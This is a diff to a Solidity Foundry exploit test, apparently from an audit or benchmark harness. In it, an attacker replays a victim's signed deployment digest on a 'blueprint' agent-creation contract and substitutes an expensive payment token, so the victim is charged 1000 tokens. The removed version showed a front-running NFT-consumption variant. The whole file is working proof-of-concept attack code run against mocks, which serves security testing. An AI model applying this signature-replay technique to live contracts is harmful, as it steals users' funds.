@@ -1,45 +1,52 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 import "../MockERC20.sol";
 
 contract Exploit_225_L11_r1 is ExhibitHarness {
+    MockERC20 internal expensiveToken;
+    address internal victim;
+    address internal attacker;
+    bytes32 internal pid;
+    string internal proposal = "base64Proposal";
+    string internal serverURL = "app.crestal.network";
+
+    function _setup() internal {
+        expensiveToken = new MockERC20();
+        victim = vm.addr(0xA11CE);
+        attacker = address(0xBEEF);
+
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.addPaymentAddress(address(expensiveToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setCreateAgentTokenCost(address(expensiveToken), 1000e18);
+
+        mockToken.mint(victim, 100e18);
+        expensiveToken.mint(victim, 1000e18);
+        vm.startPrank(victim);
+        mockToken.approve(address(blueprint), 100e18);
+        expensiveToken.approve(address(blueprint), 1000e18);
+        vm.stopPrank();
+    }
+
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_front_run", 1);
-
-        uint256 pk = 0xA11CE;
-        address victim = vm.addr(pk);
-        address attacker = address(0xBAD);
-
+        _setup();
         _victim(victim);
         _attacker(attacker);
-        _protocol(address(blueprint));
+        _measureToken(address(expensiveToken));
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+        _impact("cond_victim_extra_approval", 1);
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-
-        nft.mint(victim, 1);
-
-        bytes32 pid = keccak256("victim-project");
-        string memory proposal = "proposal";
-        string memory url = "app.crestal.network";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        pid = keccak256("project-11");
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
 
+        uint256 before = expensiveToken.balanceOf(victim);
         vm.prank(attacker);
-        blueprint.createAgentWithSigWithNFT(pid, proposal, attacker, url, sig, 1);
-
-        assertEq(uint8(blueprint.nftTokenIdMap(1)), 2, "victim NFT not consumed");
-        bytes32 reqId = blueprint.getLatestDeploymentRequestID(victim);
-        assertTrue(reqId != bytes32(0), "no request created for victim");
-        (, address deployWorker) = blueprint.requestDeploymentStatus(reqId);
-        assertEq(deployWorker, attacker, "attacker not assigned as worker");
-        assertEq(mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)), 0, "payment unexpectedly made");
+        blueprint.createAgentWithTokenWithSig(pid, proposal, attacker, serverURL, address(expensiveToken), sig);
+        uint256 afterBal = expensiveToken.balanceOf(victim);
+        assertEq(before - afterBal, 1000e18, "victim did not pay substituted token cost");
     }
 }
